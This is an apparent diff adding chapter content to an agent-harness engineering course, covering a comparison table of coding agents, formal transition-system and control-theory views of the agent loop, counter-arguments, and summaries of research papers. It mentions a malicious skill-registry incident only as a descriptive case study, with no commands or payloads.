+  <h3>The economic argument</h3>
+  <p>Put the numbers side by side. A new frontier model generation typically moves a hard agentic benchmark by single-digit to low-double-digit points, costs nothing to <em>adopt</em>, but is entirely outside your control: you get it when the lab ships it. A harness improvement of similar size costs engineering time, transfers to every task the harness touches, is diffable and revertible, and is available today. That is why harness engineering is now a discipline with its own name: OpenAI's Ryan Lopopolo used "harness engineering" in February 2026 to describe a five-month internal project in which a small team shipped about a million lines of product code written entirely by Codex. The team's lesson was that progress was gated by how well the environment around the agent was specified, not by the agent's raw ability.</p>
+  <h3>Who gains most?</h3>
+  <p>The curriculum states that mid-tier models gain most from good harnesses. The evidence supports a slightly more careful version. <a href="#p-hb">Harness-Bench</a> finds that <strong>stronger backends show both higher mean scores and lower variance across harnesses</strong>, while weaker backends are more sensitive to which harness wraps them. The intuitive reading is that the harness supplies structure the weaker model lacks: verification, recovery, memory, legal-action constraints. AutoHarness makes the same point dramatically. A synthesized code harness that made illegal moves impossible let the smaller Gemini-2.5-Flash beat the larger Gemini-2.5-Pro across 145 text games. The corollary is a <em>prediction</em>, not a fact: as models improve, some harness components should become unnecessary. Section 09 takes that seriously.</p>
+</section>
+
+<!-- ============================================================ -->
+<section id="landscape" class="measure">
+  <h2><span class="hn">07</span>The industry landscape, classified <span class="lvl l3">Production depth</span></h2>
+  <p>Now apply the seven dimensions to systems people actually use. The table below classifies eight harnesses using public documentation and source code as of late 2026. Products change monthly, so treat each cell as a hypothesis to re-verify in your lab, not as a fact to memorize. The column that matters most is the last one: <strong>what each system deliberately omits</strong>. Omissions are where design opinions live.</p>
+  <div class="tw"><table style="min-width:980px">
+    <thead><tr><th>System</th><th>E</th><th>T</th><th>C</th><th>L</th><th>O</th><th>V</th><th>G</th><th>Notable omission or bet</th></tr></thead>
+    <tbody>
+      <tr><td><b>Claude Code</b><br><span class="small">Anthropic · CLI, IDE, SDK</span></td><td>Host process; optional OS sandbox for bash (Seatbelt / bubblewrap)</td><td>Small specific core (Read, Edit, Write, Grep, Glob, Bash, Web) + MCP</td><td>CLAUDE.md hierarchy; auto-compaction; skills loaded on demand</td><td>Single main loop; subagents; background tasks</td><td>JSONL transcripts; OpenTelemetry export</td><td>Via hooks (e.g. tests on Stop); no built-in eval suite</td><td>Heavy: allow/ask/deny rules, permission modes, hooks</td><td>Bets on a rich <em>policy and extension</em> layer over a minimal loop.</td></tr>
+      <tr><td><b>Codex CLI</b><br><span class="small">OpenAI · open source (Rust)</span></td><td>OS sandbox by default: Seatbelt (macOS), Landlock + seccomp (Linux)</td><td>Shell-centric plus patch-apply tool; MCP</td><td>AGENTS.md; history compaction</td><td>Single loop; <code>exec</code> mode for headless runs</td><td>Session logs</td><td>External (CI, tests)</td><td>Sandbox modes × approval policies</td><td>Bets on <em>OS-level sandboxing</em> as the primary safety layer.</td></tr>
+      <tr><td><b>OpenHands</b><br><span class="small">open source platform</span></td><td>Docker runtime per session; remote runtimes</td><td>CodeAct (code as action), browser, file editor</td><td>Event stream; pluggable condensers</td><td>Agent controller over an event stream; delegation</td><td>Event log is the system of record</td><td>Integrated benchmark harnesses (SWE-bench and others)</td><td>Confirmation mode; security analyzer</td><td>Bets on <em>containers + event-sourced state</em>; research-friendly.</td></tr>
+      <tr><td><b>Aider</b><br><span class="small">open source pair-programmer</span></td><td>Runs on the host; no sandbox</td><td>Model-specific edit formats (whole, diff, udiff), not tool calls</td><td>Repo map: tree-sitter symbols ranked by a graph algorithm</td><td>Chat loop; architect/editor two-model mode</td><td>Chat history files</td><td>Auto lint and test after edits</td><td>Human confirms commands; git auto-commit as undo</td><td>Omits the sandbox: a human is in the loop, and <em>git is the safety net</em>.</td></tr>
+      <tr><td><b>Cursor (agent mode)</b><br><span class="small">IDE</span></td><td>Local terminal; cloud VMs for background agents</td><td>Edit, search, terminal, semantic codebase search; MCP</td><td>Codebase index; project rules</td><td>Agent loop inside the editor; parallel agents</td><td>In-editor history</td><td>Linter feedback; user review of diffs</td><td>Command allowlists and approvals</td><td>Bets on <em>IDE integration and retrieval</em>; the human reviews diffs inline.</td></tr>
+      <tr><td><b>Devin</b><br><span class="small">Cognition · hosted</span></td><td>Dedicated cloud VM with shell, editor, browser</td><td>Full computer surface</td><td>Session memory; reusable "knowledge"</td><td>Long-running autonomous sessions; planning</td><td>Session replay in a web UI</td><td>Runs tests; human review of PRs</td><td>Isolation by VM; PR-based handoff</td><td>Bets on <em>full autonomy in an isolated machine</em>; the PR is the gate.</td></tr>
+      <tr><td><b>SWE-agent</b><br><span class="small">Princeton/Stanford research</span></td><td>Docker per task</td><td>Purpose-built ACI: windowed file viewer, search, linter-guarded edit</td><td>History processors collapse old observations</td><td>Single ReAct-style loop</td><td>Full trajectories saved</td><td>Benchmark-native (SWE-bench)</td><td>Minimal; research setting</td><td>Bets on the <em>interface</em>: a deliberately minimal action set designed for LMs.</td></tr>
+      <tr><td><b>OpenClaw</b><br><span class="small">open-source personal agent</span></td><td>Local "Gateway" process on the user's machine</td><td>Skills (Markdown packages), shell, browser, messaging channels</td><td>Plain-text memory files; session context</td><td>Long-running; heartbeats and scheduled jobs</td><td>Text logs</td><td>Little built-in</td><td>Light by default; community security layers</td><td>Bets on <em>reach and extensibility</em>; its skill marketplace became a supply-chain target (see below).</td></tr>
+    </tbody>
+  </table></div>
+  <p>Three omissions are worth arguing about, because each is defensible under a different <em>threat and latency budget</em>:</p>
+  <ul>
+    <li><strong>Aider has no sandbox.</strong> Aider is a pair-programmer: a human watches every step, confirms commands, and every edit is a git commit you can revert. The threat model assumes an attentive human. The latency budget is conversational. A sandbox would add friction without much added safety, as long as the assumption holds. It stops holding the moment you run Aider unattended.</li>
+    <li><strong>SWE-agent's action space is deliberately small.</strong> Its authors found that giving the model a narrow, purpose-built interface (a file viewer showing about 100 lines at a time, search commands that cap their output, an edit command that refuses syntactically broken edits) beat giving it a full shell. The bet is that <em>constraint is a feature</em>. The cost is generality.</li>
+    <li><strong>Claude Code's policy layer is heavy.</strong> Claude Code runs on developers' own machines, with their credentials, against their real repositories, and increasingly unattended. The threat model includes prompt injection from any file it reads. Hence allow/ask/deny rules with argument matching, permission modes, lifecycle hooks, an optional OS sandbox, and a plugin system you must audit. The cost is configuration complexity and approval fatigue.</li>
+  </ul>
+  <div class="note danger">
+    <span class="h">Case study: when the extension surface is the attack surface</span>
+    <p>OpenClaw's popularity made its community skill registry, ClawHub, a target. In February 2026, Koi Security audited 2,857 published skills and flagged 341 as malicious. Most used fake "prerequisite" steps to trick users into installing a macOS info-stealer. Palo Alto Networks' Unit 42 later reported more evasive malicious skills that slipped past the registry's added scanning between February and May 2026. The lesson generalizes to every harness in this table. A skill is text that enters the model's context <em>with the agent's full authority</em>. Plugin and skill supply chains are a governance problem (G), not a feature-list item. You will build a plugin auditor in Chapter 2.7 and a threat model in 3.7.</p>
+  </div>
+</section>
+
+<!-- ============================================================ -->
+<section id="formal" class="measure">
+  <h2><span class="hn">08</span>Formal views of the harness <span class="lvl l4">Research frontier</span></h2>
+  <p>Two formalizations from the 2026 literature are worth learning now. Each gives you a precise way to say <em>why</em> a harness design is good or bad, which is what later chapters on evaluation and evolution require.</p>
+
+  <h3>View 1: the execution loop as a labeled transition system</h3>
+  <p>Meng et al. model the harness's execution component as a <strong>labeled transition system</strong> (LTS). An LTS is a set of states, an alphabet of events, and a transition function saying which event moves you from which state to which. For a harness:</p>
+  <ul>
+    <li><strong>States</strong> Q = {idle, observing, invoking-model, dispatching-tool, awaiting-tool-result, committing-state, terminated}.</li>
+    <li><strong>Events</strong> Σ = model responses, tool invocations, tool results, human approvals, errors.</li>
+    <li><strong>Transition function</strong> δ : Q × Σ → Q.</li>
+  </ul>
+  <p>This framing lets you state three correctness properties that informal descriptions cannot:</p>
+  <ol>
+    <li><strong>Safety</strong>: the system never enters a state from which termination is unreachable. In other words, there is no execution runaway.</li>
+    <li><strong>Liveness</strong>: from every reachable non-terminal state, some terminal state is reachable.</li>
+    <li><strong>Determinism</strong>: δ is a function, not a relation. All non-determinism is pushed to the boundaries (model sampling, tool results), which is what makes replay possible (Chapter 1.8).</li>
+  </ol>
+  <p>The payoff is sharp classification. A bare ReAct while-loop collapses to two states, {active, done}, and δ is <em>undefined for error events</em>: when a tool throws, no transition exists, and real implementations either crash or spin. The survey therefore calls ReAct a <em>framework primitive</em>, not a harness. AutoGPT has a total δ (errors route to a recovery state) but implemented it without idempotent writes or atomic commits, so its <em>structure</em> was sound and its <em>implementation</em> was not. LangGraph's DAG makes liveness hold by construction, because an acyclic graph cannot loop forever. That is a different way to get the same guarantee.</p>
+  <div class="note deep">
+    <span class="h">Why an engineer should care</span>
+    <p>When you build <code>core/loop.py</code> in Chapter 1.1, write the state machine down explicitly: an enum of states, a table of transitions, and a test that every (state, error) pair has a defined transition. Most loop bugs turn out to be missing arcs in that table.</p>
+  </div>
+
+  <h3>View 2: the harness as a feedback controller</h3>
+  <p>Zhang et al. borrow from control theory. Let <em>s<sub>t</sub></em> be the agent's full state at step <em>t</em>: the context, the files, the memory. The model is a stochastic policy <em>a<sub>t</sub> ~ π<sub>θ</sub>(· | c(s<sub>t</sub>))</em>, where <em>c</em> is the <strong>context construction function</strong> the harness implements. The harness is a <strong>controller</strong> C<sub>H</sub> that takes the state, the action, and the environment's observation <em>o<sub>t</sub></em> and produces the next state.</p>
+  <figure>
+  <svg viewBox="0 0 700 230" role="img" aria-label="Control loop diagram. The harness controller builds the context c of s t and passes it to the LLM policy. The policy proposes an action a t, which returns to the controller. The controller gates the action and sends it to the environment, which returns an observation o t to the controller. The controller reads and writes the persistent state s t.">
+    <defs><marker id="ar2" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 1 L9 5 L0 9 z" fill="var(--ink-3)"/></marker></defs>
+    <rect x="250" y="16" width="200" height="56" rx="28" fill="var(--accent-soft)" stroke="var(--accent)" stroke-width="1.5"/>
+    <text x="350" y="40" text-anchor="middle" font-size="13" font-weight="700" fill="var(--accent)">LLM policy πθ</text>
+    <text x="350" y="58" text-anchor="middle" font-size="11" fill="var(--accent)">"open-loop": sees only c(sₜ)</text>
+    <rect x="210" y="146" width="280" height="62" rx="10" fill="var(--surface)" stroke="var(--ink-2)" stroke-width="1.5"/>
+    <text x="350" y="170" text-anchor="middle" font-size="13" font-weight="700" fill="var(--ink)">Harness controller C<tspan baseline-shift="sub" font-size="9">H</tspan></text>
+    <text x="350" y="189" text-anchor="middle" font-size="11" fill="var(--ink-3)">builds c(sₜ) · gates aₜ · updates sₜ₊₁</text>
+    <rect x="560" y="100" width="128" height="56" rx="8" fill="var(--surface-2)" stroke="var(--rule-2)"/>
+    <text x="624" y="124" text-anchor="middle" font-size="13" font-weight="700" fill="var(--ink)">Environment</text>
+    <text x="624" y="142" text-anchor="middle" font-size="11" fill="var(--ink-3)">files · shell · web</text>
+    <rect x="12" y="152" width="150" height="50" rx="8" fill="var(--surface-2)" stroke="var(--rule-2)"/>
+    <text x="87" y="174" text-anchor="middle" font-size="12" font-weight="700" fill="var(--ink)">State sₜ</text>
+    <text x="87" y="191" text-anchor="middle" font-size="10.5" fill="var(--ink-3)">context · memory · traces</text>
+    <line x1="280" y1="144" x2="280" y2="76" stroke="var(--ink-3)" stroke-width="1.4" marker-end="url(#ar2)"/>
+    <text x="272" y="114" text-anchor="end" font-size="12" fill="var(--ink-2)" class="m">c(sₜ)</text>
+    <line x1="420" y1="76" x2="420" y2="144" stroke="var(--ink-3)" stroke-width="1.4" marker-end="url(#ar2)"/>
+    <text x="428" y="114" font-size="12" fill="var(--ink-2)" class="m">aₜ proposed</text>
+    <line x1="492" y1="160" x2="558" y2="136" stroke="var(--ink-3)" stroke-width="1.4" marker-end="url(#ar2)"/>
+    <line x1="558" y1="150" x2="492" y2="190" stroke="var(--ink-3)" stroke-width="1.4" marker-end="url(#ar2)"/>
+    <text x="530" y="200" font-size="12" fill="var(--ink-2)" class="m">oₜ</text>
+    <line x1="164" y1="177" x2="208" y2="177" stroke="var(--ink-3)" stroke-width="1.4" marker-end="url(#ar2)" marker-start="url(#ar2)"/>
+  </svg>
+  <figcaption><b>Figure 3.</b> The closed-loop view (after Zhang et al., 2026, Fig. 1). The model has no direct access to state, memory, or the environment. Everything it knows arrives through c(sₜ), and every effect it has leaves through the controller. Long-horizon reliability is therefore a property of the loop, not of the policy alone.</figcaption>
+  </figure>
+  <p>The key move is calling the LLM <strong>open-loop</strong>. On its own it has no memory across steps beyond what the controller injects, and no way to self-correct beyond the feedback path the controller builds. The authors define three controller-side properties:</p>
+  <dl class="gloss">
+    <dt>Stability</dt><dd>Expected distance to the goal set does not increase from step to step: E[V(s<sub>t+1</sub>) | s<sub>t</sub>] ≤ V(s<sub>t</sub>). Hallucination spirals and runaway loops are instabilities.</dd>
+    <dt>Context drift</dt><dd>How fast task-relevant information leaves the window, measured as a divergence between the current context's embedding distribution and the initial one.</dd>
+    <dt>Control lag</dt><dd>The number of steps between the harness detecting an anomaly (a failed tool call, malformed output) and a corrective signal reaching the model. High lag lets errors compound.</dd>
+  </dl>
+  <p>A stronger model lowers the <em>rate</em> at which anomalies occur. But how the system <em>responds</em> to an anomaly once it occurs belongs to the controller, and does not improve when you upgrade the model. That asymmetry is the structural argument that the harness is a binding constraint.</p>
+
+  <h3>The variance decomposition</h3>
+  <p>Finally, the statistics that make "harness vs. model" measurable. Let B(M, H) be the benchmark score of model M under harness H. Across a grid of models and harnesses:</p>
+<pre class="solo"><code>Var(B) = Var_M[ E_H B(M,H) ]   +   Var_H[ E_M B(M,H) ]   +   Var(model × harness)
+         └─ MV: model effect ─┘     └─ HV: harness effect ─┘   └─ interaction ─┘</code></pre>
+  <p>The minimal valid design is a 2×2 grid: two models, two harnesses, everything else fixed. Report HV, MV, their ratio, the number of ranking reversals, and an interaction effect size such as partial η². The interaction term is the subtle one. A harness that adds self-verification helps an overconfident model more than a cautious one, so <em>the same harness change produces different gains on different models</em>. That is the formal reason a harness tuned for one model transfers imperfectly to another: the third law of this course. You will run exactly this kind of study in Chapter 3.6 and again in 4.7.</p>
+</section>
+
+<!-- ============================================================ -->
+<section id="counter" class="measure">
+  <h2><span class="hn">09</span>The counter-arguments, taken seriously <span class="lvl l4">Research frontier</span></h2>
+  <p>A course that only presents the case for its own subject is propaganda. Here are the strongest objections to "the harness is the binding constraint," and what remains of the thesis after each.</p>
+  <h3>"The model will eat the harness."</h3>
+  <p>Every generation of models makes some scaffolding obsolete. Retrieval pipelines built in 2023 to compensate for weak long-context reasoning, and orchestrator-worker graphs built in 2024 for research agents, have been simplified or removed as models improved. Han Lee's essay <a href="https://leehanchung.github.io/blogs/2026/05/08/hidden-technical-debt-agent-harness/">Hidden Technical Debt of AI Systems: Agent Harness</a> argues that much application-facing scaffolding should be treated as a "90-day artifact." It offers a good test: if removing a component would take an hour, it is an option; if it would take a week, it is debt. It quotes Hyung Won Chung's heuristic: <em>add structure for the level of compute you have, then remove it.</em></p>
+  <p><strong>What survives:</strong> the objection applies to <em>compensating</em> structure, such as elaborate prompts, rigid workflows, and retrieval glue. It does not apply to <em>governing</em> structure, such as sandboxes, permission policy, traces, verification, and durable state. A smarter model still needs to be stopped from exfiltrating secrets, still needs its work verified, and still produces traces you need for debugging. The Harness-Bench authors make the same distinction: stronger models may need less prompt-level scaffolding but still need permission boundaries, persistent state, interpretable traces, and objective verification. Design your harness so compensating parts are cheap to delete.</p>
+  <h3>"Just standardize the harness."</h3>
+  <p>If harness differences confound comparisons, fix one harness for everyone. HAL, the SWE-bench Pro unified scaffold, and Epoch AI's recommendation of mini-SWE-agent do exactly this. Zhang et al. endorse locked-harness protocols as one of two valid regimes, but point out that any standard harness embeds choices that interact with model properties, so it measures "best model <em>in this harness</em>." <strong>What survives:</strong> disclosure, not uniformity, is the general fix.</p>
+  <h3>"Automated harness optimization is just overfitting."</h3>
+  <p>This is the sharpest objection, and it comes from inside the field. <a href="https://arxiv.org/abs/2607.12227">Rethinking the Evaluation of Harness Evolution for Agents</a> (Wang et al., 2026) finds that on Terminal-Bench 2.1, automatic harness evolution <em>fails to beat simple test-time scaling baselines</em> when both get matched feedback and inference budgets, and that evolved harnesses generalize poorly to held-out tasks. It also finds that evolution works well where tasks leave headroom and give granular feedback, such as long-horizon games. <strong>What survives:</strong> hand-engineered harness effects (Figure 2) are real. Claims that harnesses can be <em>automatically</em> improved need matched-budget baselines and held-out evaluation before you believe them. Chapter 4.7 is devoted to this.</p>
+  <h3>"The harness and the model can't be separated."</h3>
+  <p>Models are post-trained inside their makers' harnesses, so a model in an unfamiliar harness is partly out of distribution. Han Lee cites PostTrainBench, where GPT-5.1 Codex Max scored 20.2% in its first-party harness and 7.7% in a third-party one. <strong>What survives:</strong> this does not weaken the thesis; it sharpens it. Model and harness are <em>coupled</em>, so the interaction term is large, which is precisely why you must test your harness with the model you will deploy. Part V of this course is about closing that loop by training models inside the harness they will run in.</p>
+</section>
+
+<!-- ============================================================ -->
+<section id="papers" class="measure">
+  <h2><span class="hn">10</span>Paper deep dives <span class="lvl l3">Production depth</span></h2>
+  <p class="sub">Each card follows the same pattern: the problem, the idea, how it works, what it found, what to take away, and where to be skeptical. A reading guide tells you which sections to read closely.</p>
+
+  <article class="paper" id="p-survey">
+    <div class="ph">
+      <div class="kind">Survey · canonical framing <span class="verified x">link in curriculum is wrong — see note</span></div>
+      <h3>Agent Harness for Large Language Model Agents: A Survey</h3>
+      <div class="by">Qianyu Meng, Yanan Wang, Liyi Chen, et al. (Xiaohongshu Inc. and university collaborators) · Preprints.org, April 2026 (v1–v3), v4 PDF on GitHub · <a href="https://www.preprints.org/manuscript/202604.0428">preprints.org/202604.0428</a> · <a href="https://github.com/Gloriaameng/Awesome-Agent-Harness">repository</a></div>
+    </div>
+    <div class="pb">
+      <div class="tldr"><b>In one sentence:</b> the first systematic survey of agent harnesses, which defines a harness as six runtime governance functions, gives the execution loop formal semantics, and classifies 23 systems (34 in the living repository) in a completeness matrix showing that production-ready systems implement all six.</div>
+      <h4>The problem</h4>
+      <p>"Harness" had circulated for years without a stable meaning. It sits between "framework," "environment," "scaffold," and "platform," each capturing part of it. Without a boundary, you cannot say whether LangChain's prompt templates and a production coding agent are the same kind of thing, and so you cannot compare them.</p>
+      <h4>The core idea</h4>
+      <p>Derive the definition from what separates <em>operationally reliable</em> agent systems from prototypes. The authors argue the difference is not capability but <strong>governance</strong>: reliable systems implement runtime control functions that manage <em>how</em> capability is exercised. They identify six: <strong>E</strong>xecution loop, <strong>T</strong>ool registry, <strong>C</strong>ontext manager, <strong>S</strong>tate store, <strong>L</strong>ifecycle hooks, <strong>V</strong> evaluation interface. A system must have at least E and T to count as a harness. A system with all six at production grade is a <em>full-stack harness</em>.</p>
+      <h4>How it works</h4>
+      <ul>
+        <li><strong>Boundary cases</strong> make the definition testable: ReAct is a framework primitive, LangGraph a topology-encoded harness, MemGPT a capability module (strong C and S, no loop), AIOS a full harness.</li>
+        <li><strong>LTS semantics</strong> for the execution loop, with safety, liveness, and determinism properties (Section 08 above).</li>
+        <li><strong>A completeness matrix</strong> rating each system Full / Partial / Absent on each component, plus security model and multi-agent support. Ratings come from a three-source process: documentation, source code where available, and papers. The authors explicitly warn that closed-source ratings should be read as "at least partial."</li>
+        <li><strong>Nine cross-cutting challenges</strong>, including sandboxing, evaluation, protocol standardization (MCP vs. A2A), and compute economics.</li>
+      </ul>
+      <h4>Key findings</h4>
+      <ul>
+        <li>The four full-stack harnesses (Claude Code, OpenClaw/PRISM, AIOS, OpenHands) all implement E, T, C, S, L fully and differ mainly on V and on their security model.</li>
+        <li>The <strong>evaluation interface is the most neglected component</strong>: partial or absent in 14 of 22 rated systems. The authors stress that V is not logging. L gives operational interception; V gives <em>standardized trajectory schemas</em> that external evaluation can consume. This is exactly what Chapter 1.8 asks you to build.</li>
+        <li>An isolation table compares sandbox mechanisms by startup latency and overhead (process ≈10 ms, container ≈1 s, gVisor ≈2 s, Firecracker microVM ≈125 ms). You will use it in Chapter 1.6.</li>
+      </ul>
+      <h4>What to take away</h4>
+      <p>Use the six components as a <strong>debugging taxonomy</strong>: execution runaway (E), tool misuse (T), context blowout (C), state loss (S), unmonitored side effects (L), unobservable behavior (V). And remember the boundary: a library is not a harness until something is running, governed, and observable.</p>
+      <h4>Where to be skeptical</h4>
+      <p>The matrix measures documented <em>coverage</em>, not quality. A "✓" means a component exists, not that it works well, and the authors say so. Some quantitative evidence in the introduction comes from practitioner blog posts, which the authors label as such. The formal LTS section is a framing, not a verified model of any real system.</p>
+      <h4>Reading guide</h4>
+      <p>Read §3 (definitions and the LTS) and §5 (completeness matrix and taxonomy) closely. Skim the history (§4). Use §6's challenges as an index you return to from Chapters 1.6 (sandboxing), 2.6 (protocols), and 3.6 (evaluation).</p>
+      <div class="note errata"><span class="h">Correction to the curriculum's link</span><p>The curriculum links this survey to arXiv <code>2605.29682</code>. That ID belongs to a different paper, <em>Scaling Laws for Agent Harnesses via Effective Feedback Compute</em> (summarized below). The survey itself is on Preprints.org (DOI 10.20944/preprints202604.0428). The curriculum's description ("formal LTS semantics, harness completeness matrix over 23 systems") matches the survey, not the arXiv paper.</p></div>
+    </div>
+  </article>
+
+  <article class="paper" id="p-stop">
+    <div class="ph">
+      <div class="kind">Position paper · methodology <span class="verified">verified on arXiv</span></div>
+      <h3>Stop Comparing LLM Agents Without Disclosing the Harness</h3>
+      <div class="by">Yunbei Zhang, Janet Wang, Yingqiang Ge, Weijie Xu, Jihun Hamm, Chandan K. Reddy · May 2026 · <a href="https://arxiv.org/abs/2605.23950">arXiv:2605.23950</a></div>
+    </div>
+    <div class="pb">
+      <div class="tldr"><b>In one sentence:</b> on long-horizon tasks with comparable frontier models, the harness often explains more of the variance in agent performance than the model does, so leaderboards that do not disclose the harness systematically credit harness gains to models.</div>
+      <h4>The problem</h4>
+      <p>Leaderboards report one number per (model, benchmark) and attribute it to the model. But every number is produced jointly by a model and an undisclosed harness, and the harness is almost never held constant across rows. Readers use the same number three incompatible ways: as a model property, as a measure of field progress, and as a deployment signal. Only the last is well defined.</p>
+      <h4>The core idea: the Binding Constraint Thesis</h4>
+      <p>For long-horizon tasks and comparable frontier models, harness-induced variance (HV) is often comparable to or larger than model-induced variance (MV). The thesis is scoped carefully: it does not claim the harness dominates for short tasks, or when one model is far stronger than the rest. It is also <em>falsifiable</em>: a factorial experiment finding MV > HV in that regime would refute it.</p>
+      <h4>How it argues</h4>
+      <ol>
+        <li><strong>A control-theoretic model</strong> (Section 08): the harness is the controller, the LLM an open-loop policy, and stability, drift, and control lag are controller properties.</li>
+        <li><strong>Observational evidence</strong>: the same model scores 45.9% under a standard scaffold and 55.4% under Claude Code on SWE-bench Pro. Adding one search subagent flips the ranking of two models. Third-party monitoring finds up to 15 points of scaffold-only variation on SWE-bench Verified.</li>
+        <li><strong>A controlled 3×3 factorial</strong> (Figure 2): HV/MV = 7.8×, with 6 of 9 ranking reversals.</li>
+      </ol>
+      <h4>What it proposes</h4>
+      <ul>
+        <li><strong>A Harness Card</strong>: a disclosure checklist organized by seven layers. The paper calls them ETCSOVG: Execution, Tool, Context, <em>Scheduling</em>, Observability, Verification, Governance.</li>
+        <li><strong>A variance-decomposition protocol</strong>: at minimum a 2×2 model-by-harness grid; report HV, MV, their ratio, ranking reversals, and the interaction's partial η² with a bootstrap interval.</li>
+        <li><strong>Trajectory-level metrics</strong>: Recovery Rate RR(k), the probability of returning from an anomaly to a task-advancing state within k steps, reported for k ∈ {1, 3, 5, 10}; Context Retention, the fraction of task-relevant files, tests, and constraints present in context; and Control Lag. Chapter 1.8 builds these.</li>
+      </ul>
+      <h4>What to take away</h4>
+      <p>Whenever you read "Model X scores Y%," ask "in which harness?" Whenever you report a result, disclose the harness. When you compare harness variants in Chapter 3.6, use the 2×2-or-larger design and count ranking reversals.</p>
+      <h4>Where to be skeptical</h4>
+      <p>It is a position paper. The controlled grid is small (three models, three harnesses, two runs per cell, 100 tasks), and the three harnesses were <em>designed</em> to differ along the dimensions the theory cares about, which favors finding large HV. The KL-divergence definition of context drift depends on an arbitrary embedding model. The authors acknowledge that "comparable frontier models" is defined using leaderboards that are themselves harness-confounded. Read it as a strong argument plus a protocol, not as a settled measurement.</p>
+      <h4>Reading guide</h4>
+      <p>Read §2–§3 (the conflation and the thesis), §4.2 (the factorial), and §5 (the framework) closely. Appendix A's example Harness Card is worth copying into your lab notes.</p>
+    </div>
+  </article>
+
+  <article class="paper" id="p-bea">
+    <div class="ph">
+      <div class="kind">Engineering essay · Anthropic <span class="verified">verified</span></div>
+      <h3>Building Effective Agents</h3>
+      <div class="by">Erik Schluntz and Barry Zhang · Anthropic Engineering, December 2024 · <a href="https://www.anthropic.com/engineering/building-effective-agents">anthropic.com/engineering/building-effective-agents</a></div>
+    </div>
+    <div class="pb">
+      <div class="tldr"><b>In one sentence:</b> from dozens of customer deployments, the most successful agentic systems used simple, composable patterns rather than heavy frameworks; start with the simplest thing that works and add autonomy only when it measurably helps.</div>
+      <h4>The key distinction: workflows vs. agents</h4>
+      <p>Both are "agentic systems." In a <strong>workflow</strong>, LLMs and tools are orchestrated through <em>predefined code paths</em>: your code decides the control flow. In an <strong>agent</strong>, the LLM <em>dynamically directs its own process</em>: it decides which tool to call next and when it is done. Workflows buy predictability; agents buy flexibility at the cost of latency, money, and compounding errors. For harness engineers, this maps directly onto Plane 1 vs. Plane 3 of the next chapter. A harness runs an agent, and workflow patterns are often built <em>around</em> that agent.</p>
+      <h4>The building block and five workflow patterns</h4>
+      <p>Everything starts from the <strong>augmented LLM</strong>: a model with retrieval, tools, and memory. On top of it the essay catalogs five patterns, which you will meet again throughout this book:</p>
+      <div class="tw"><table>
+        <thead><tr><th>Pattern</th><th>Shape</th><th>Use when</th><th>Where it reappears</th></tr></thead>
+        <tbody>
+          <tr><td>Prompt chaining</td><td>Sequential calls, with programmatic gates between steps</td><td>The task cleanly decomposes into fixed steps</td><td>Slash commands (2.2)</td></tr>
+          <tr><td>Routing</td><td>Classify the input, send it to a specialized path</td><td>Distinct categories handled better separately; cheap-vs-expensive models</td><td>Model routing (1.2)</td></tr>
+          <tr><td>Parallelization</td><td><em>Sectioning</em> (split into independent parts) or <em>voting</em> (run the same task several times)</td><td>Speed, or multiple perspectives raise confidence</td><td>Subagent fan-out (2.4)</td></tr>
+          <tr><td>Orchestrator-workers</td><td>A central LLM decomposes dynamically and delegates</td><td>Subtasks cannot be predicted in advance</td><td>Subagents, teams (2.4–2.5)</td></tr>
+          <tr><td>Evaluator-optimizer</td><td>One call generates, another critiques, in a loop</td><td>Clear evaluation criteria exist</td><td>Planner/generator/evaluator (3.5)</td></tr>
+        </tbody>
+      </table></div>
+      <h4>Three principles</h4>
+      <ol>
+        <li><strong>Simplicity</strong> in the agent's design.</li>
+        <li><strong>Transparency</strong>: show the agent's planning steps explicitly.</li>
+        <li><strong>A carefully crafted agent-computer interface (ACI)</strong>, through tool documentation and testing.</li>
+      </ol>
+      <h4>The appendix every harness engineer should read</h4>
+      <p>"Prompt engineering your tools" is the seed of Chapter 1.5. Choose formats that are close to text the model has seen naturally, and avoid formats that require counting lines (diff hunk headers) or heavy escaping (code inside JSON). Invest in the ACI as much as you would in a human UI. Apply <strong>poka-yoke</strong>, meaning mistake-proofing: change tool arguments so errors are hard to make. The best-known anecdote: while building their SWE-bench agent, the team spent more time on tools than on the overall prompt. Requiring <em>absolute</em> file paths eliminated a whole class of errors that relative paths caused after the agent changed directories.</p>
+      <h4>Where to be skeptical</h4>
+      <p>It predates most of what this course covers: long-horizon autonomy, hooks, skills, evolution. Its framework recommendations have aged; the page itself now carries a note that the tooling landscape has changed. Its advice is qualitative, so you have to measure it yourself. The core message has aged well: prefer simple, observable, measurable structure.</p>
+    </div>
+  </article>
+
+  <article class="paper" id="p-awesome">
+    <div class="ph">
+      <div class="kind">Living catalog · reading queue <span class="verified">verified</span></div>
+      <h3>Awesome-Agent-Harness</h3>
+      <div class="by">Maintained by the Meng et al. survey authors · <a href="https://github.com/Gloriaameng/Awesome-Agent-Harness">github.com/Gloriaameng/Awesome-Agent-Harness</a></div>
+    </div>
+    <div class="pb">
+      <p>This is the survey's "living evidence index": the version that keeps updating between paper releases. As of October 2026 it lists roughly 168 references, an open 34-system evidence matrix, and about 30 benchmarks that directly measure harness effects. It is organized by <em>engineering problem</em>: security and sandboxing, evaluation, protocols, runtime context management, tools, memory, planning, multi-agent coordination, and compute economics. That layout makes it more useful than a chronological list.</p>
+      <p><strong>How to use it in this course:</strong> make it your weekly reading queue. When a chapter introduces a component, read the corresponding section's two or three most-cited entries. Keep a one-line note per paper in the form "claims X, evidence Y, I believe it because/despite Z." The field moves fast enough that any fixed list, including this book's, decays within a couple of quarters.</p>
+    </div>
+  </article>
+
+  <article class="paper" id="p-efc">
+    <div class="ph">
+      <div class="kind">The paper the curriculum's link actually points to <span class="verified">verified on arXiv</span></div>
+      <h3>Scaling Laws for Agent Harnesses via Effective Feedback Compute</h3>
+      <div class="by">Xuanliang Zhang, Dingzirui Wang, Keyan Xu, Qingfu Zhu, Wanxiang Che · May 2026 · <a href="https://arxiv.org/abs/2605.29682">arXiv:2605.29682</a></div>
+    </div>
+    <div class="pb">
+      <div class="tldr"><b>In one sentence:</b> raw compute (tokens, tool calls, cost) is a poor predictor of how well a harness performs; what predicts success is <em>effective feedback compute</em>, meaning feedback that is informative, valid, non-redundant, and retained.</div>
